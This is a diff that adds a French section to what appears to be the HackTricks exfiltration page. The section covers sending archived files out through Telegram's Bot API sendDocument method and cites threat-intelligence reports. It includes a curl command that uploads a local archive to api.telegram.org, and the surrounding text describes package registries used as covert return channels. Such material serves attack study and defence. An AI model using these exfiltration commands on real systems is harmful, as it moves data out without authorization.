@@ -292,6 +292,18 @@ Notes:
 ../generic-methodologies-and-resources/basic-forensic-methodology/specific-software-file-type-tricks/discord-cache-forensics.md
 {{#endref}}
 
+## <span class="translation-source-anchor" id="telegram-bot-api-file-upload"></span>Téléversement de fichiers via l’API Bot de Telegram
+
+Les fichiers préparés peuvent être archivés et envoyés via HTTPS dans une conversation Telegram à l’aide de la méthode `sendDocument` de l’API Bot. Le cas cité a utilisé ce canal pour exfiltrer une archive.<sup>[[16]](#references)[[17]](#references)</sup>
+
+L’expéditeur doit disposer d’un jeton de bot valide et d’une conversation de destination dans laquelle le bot peut publier. Indiquez la conversation dans `chat_id` et l’archive locale dans le champ `document` de type multipart/form-data. L’API hébergée limite actuellement les documents à 50 Mo ; vérifiez le champ JSON `ok` pour distinguer une réussite d’une erreur de l’API.<sup>[[18]](#references)</sup>
+
+```bash
+curl -sS -X POST "https://api.telegram.org/bot${BOT_TOKEN}/sendDocument" \
+  -F "chat_id=${CHAT_ID}" \
+  -F 'document=@./archive.zip'
+```
+
 ## <span class="translation-source-anchor" id="registry-artifacts-as-a-return-channel"></span>Artefacts du registre comme canal de retour
 
 Lorsque du code s’exécute déjà dans un processus de build ou un worker de documentation et peut s’authentifier auprès d’un registre de paquets, le registre lui-même peut servir de canal de retour. Dans les exemples GemStuffer, une charge utile a créé un **nouveau gem** avec des fichiers de réponse récupérés et a tenté de le publier via RubyGems' `/api/v1/gems` ; une autre a écrit la réponse récupérée dans `README.md`, supprimé son chargeur `.yardopts`, et a tenté de publier une **nouvelle version du même gem**. Cela diffère d’un hook exécuté lors de l’installation et nécessite un identifiant de publication valide ainsi qu’un accès sortant au registre.<sup>[[12]](#references)[[13]](#references)[[14]](#references)</sup>
@@ -673,5 +685,6 @@ Copiez-collez ensuite le texte dans le shell Windows ; un fichier nommé nc.exe 
 - [13] [Recherche en sécurité de JFrog – analyse de GemStuffer](https://research.jfrog.com/post/gemstuffer-openai-rubygems)
 - [14] [API de RubyGems.org – méthodes pour les gems et les webhooks](https://guides.rubygems.org/rubygems-org-api/)
 - [15] [Bitdefender – 3AM s’attaque aux écoles européennes](https://www.bitdefender.com/en-us/blog/businessinsights/3am-ransomware-hybrid-ai-attack)
-
-{{#include ../banners/hacktricks-training.md}}
+- [16] [Virus Bulletin - Gorbag : des orcs à la frontière (livre blanc)](https://virusbulletin.com/uploads/pdf/conference/vb2026/papers/Gorbag-Orcs-at-the-border.pdf)
+- [17] [ESET Research - Gorbag : des orcs à la frontière, collectant des renseignements depuis l’Ukraine](https://welivesecurity.com/en/eset-research/gorbag-orcs-border-harvesting-intelligence-ukraine)
+- [18] [API Bot Telegram - sendDocument](https://core.telegram.org/bots/api#senddocument)
